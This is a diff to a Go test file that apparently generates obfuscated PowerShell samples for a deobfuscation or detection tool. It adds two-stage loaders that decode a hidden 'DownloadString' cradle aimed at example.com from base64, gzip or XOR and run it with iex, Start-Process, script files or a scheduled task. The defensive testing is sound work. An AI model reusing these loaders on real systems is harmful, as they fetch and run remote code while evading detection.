@@ -18,8 +18,8 @@ import (
 type pattern struct {
 	name string
 	// in is the line. {P} is the payload in a string: code that loads
-	// http://example.com/<name>. The other names in braces are forms of it;
-	// see fill.
+	// http://example.com/<name>. The other names in braces are forms of it, or
+	// of code that puts it together and runs it (E…); see fill.
 	in string
 	// gap says why the payload does not come out, for those where it does not.
 	gap string
@@ -69,6 +69,18 @@ var patterns = []pattern{
 	{"gzip-copyto", `$b='{GZ}';$i=New-Object IO.MemoryStream(,[Convert]::FromBase64String($b));$o=New-Object IO.MemoryStream;$g=New-Object IO.Compression.GzipStream $i,([IO.Compression.CompressionMode]::Decompress);$g.CopyTo($o);iex([Text.Encoding]::UTF8.GetString($o.ToArray()))`, ""},
 	{"gzip-start-process", `cmd /c powershell -nop -w hidden -c $b='{GZ}';$s=New-Object IO.MemoryStream(,[Convert]::FromBase64String($b));iex (New-Object IO.StreamReader(New-Object IO.Compression.GzipStream($s,[IO.Compression.CompressionMode]::Decompress))).ReadToEnd();`, ""},
 
+	// a script in the bytes that is obfuscated itself, and is not run as it stands
+	{"two-stage-try", `$t=[Text.Encoding]::UTF8.GetString([Convert]::FromBase64String('{E8}'));try{iex $t}catch{}`, ""},
+	{"two-stage-if", `$b='{E8}';$t=[Text.Encoding]::UTF8.GetString([Convert]::FromBase64String($b));if($t){iex $t}`, ""},
+	{"two-stage-start-process", `Start-Process powershell -ArgumentList ([Text.Encoding]::Unicode.GetString([Convert]::FromBase64String('{E16}')))`, ""},
+	{"two-stage-out-file", `[Text.Encoding]::UTF8.GetString([Convert]::FromBase64String('{E8}')) | Out-File $env:TEMP\a.ps1`, ""},
+	{"two-stage-write-all-text", `[IO.File]::WriteAllText('a.ps1',([Text.Encoding]::UTF8.GetString([Convert]::FromBase64String('{E8}'))));.\a.ps1`, ""},
+	{"two-stage-set-content", `$b='{E8}';Set-Content a.ps1 ([Text.Encoding]::UTF8.GetString([Convert]::FromBase64String($b)));.\a.ps1`, ""},
+	{"two-stage-schtasks", `schtasks /create /tn Updater /tr ([Text.Encoding]::UTF8.GetString([Convert]::FromBase64String('{E8}')))`, ""},
+	{"two-stage-addscript", `$e=[Text.Encoding]::UTF8.GetString([Convert]::FromBase64String('{E8}'));$p=[PowerShell]::Create();$p.AddScript($e).Invoke()`, ""},
+	{"two-stage-gzip-reader", `$m=New-Object IO.MemoryStream(,[Convert]::FromBase64String('{EGZ}'));$r=New-Object IO.StreamReader(New-Object IO.Compression.GzipStream($m,[IO.Compression.CompressionMode]::Decompress));$t=$r.ReadToEnd();$r.Close();try{iex $t}catch{}`, ""},
+	{"two-stage-xor", `$t=-join([Convert]::FromBase64String('{EXOR}')|%{[char]($_ -bxor 35)});if($t){iex $t}`, ""},
+
 	// hex, octal, binary, decimal
 	{"hex-pairs", `$h='{HEX}';iex(-join($h -split '(..)' | ?{$_} | %{[char][convert]::ToInt32($_,16)}))`, ""},
 	{"hex-dashes", `$h='{HEX-}';iex(-join($h -split '-' | %{[char][convert]::ToInt32($_,16)}))`, ""},
@@ -102,7 +114,7 @@ var patterns = []pattern{
 	// Invoke-Expression by other names
 	{"iex-comspec", `& ($env:ComSpec[4,15,25]-join'') ('IEX (New-Object Net.WebClient).Downlo'+'adString(''http://exam'+'ple.com/iex-comspec'')')`, ""},
 	{"iex-pshome", `.($PSHome[4]+$PSHome[30]+'x') ('IEX (New-Object Net.WebClient).Downlo'+'adString(''http://exam'+'ple.com/iex-pshome'')')`, ""},
-	{"iex-gcm", `$b='{B8}';&(gcm i*x)([Text.Encoding]::UTF8.GetString([Convert]::FromBase64String($b)))`, "what a wildcard finds depends on the machine; the URL shows"},
+	{"iex-gcm", `$b='{B8}';&(gcm i*x)([Text.Encoding]::UTF8.GetString([Convert]::FromBase64String($b)))`, ""},
 	{"iex-gcm-name", `$b='{B8}';.(Get-Command Invoke-Expression)([Text.Encoding]::UTF8.GetString([Convert]::FromBase64String($b)))`, ""},
 	{"iex-gal", `$b='{B8}';&(gal iex)([Text.Encoding]::UTF8.GetString([Convert]::FromBase64String($b)))`, ""},
 	{"iex-format", `$b='{B8}';&('{1}{0}' -f 'ex','i')([Text.Encoding]::UTF8.GetString([Convert]::FromBase64String($b)))`, ""},
@@ -128,23 +140,29 @@ func fill(name, in string) (line, payload string) {
 		}
 		return strings.Join(out, sep)
 	}
-	packed := func(w io.WriteCloser, buf *bytes.Buffer) string {
-		_, _ = w.Write([]byte(payload))
+	packed := func(s string, w io.WriteCloser, buf *bytes.Buffer) string {
+		_, _ = w.Write([]byte(s))
 		_ = w.Close()
 		return b64(buf.Bytes())
 	}
-	var gz, df bytes.Buffer
-	deflater, _ := flate.NewWriter(&df, flate.BestCompression)
-	xored := []byte(payload)
-	for i := range xored {
-		xored[i] ^= 35
+	xored := func(s string) string {
+		b := []byte(s)
+		for i := range b {
+			b[i] ^= 35
+		}
+		return b64(b)
 	}
+	hidden := `iex ('IEX (New-Object Net.WebClient).DownloadString(''http://exam'+'ple.com/` + name + `'')')`
+	var gz, df, egz bytes.Buffer
+	deflater, _ := flate.NewWriter(&df, flate.BestCompression)
 	forms := map[string]string{
 		"P": payload, "B8": b64([]byte(payload)), "B16": encoded(payload), "B8B8": b64([]byte(b64([]byte(payload)))),
-		"BR": b64([]byte(backwards(payload))), "GZ": packed(gzip.NewWriter(&gz), &gz), "DF": packed(deflater, &df), "XOR": b64(xored),
+		"BR": b64([]byte(backwards(payload))), "GZ": packed(payload, gzip.NewWriter(&gz), &gz), "DF": packed(payload, deflater, &df), "XOR": xored(payload),
 		"HEX": hex.EncodeToString([]byte(payload)), "HEX-": list("%02X", "-"),
 		"OCT": list("%o", ","), "BIN": list("%b", ","), "DEC": list("%d", " "), "DEC,": list("%d", ","),
 	}
+	forms["E8"], forms["E16"], forms["EXOR"] = b64([]byte(hidden)), encoded(hidden), xored(hidden)
+	forms["EGZ"] = packed(hidden, gzip.NewWriter(&egz), &egz)
 	forms["B8R"], forms["B16R"] = backwards(forms["B8"]), backwards(forms["B16"])
 	forms["B16#"] = strings.ReplaceAll(forms["B16"], "A", "#")
 	for _, n := range []string{"B8", "B16", "DF"} {
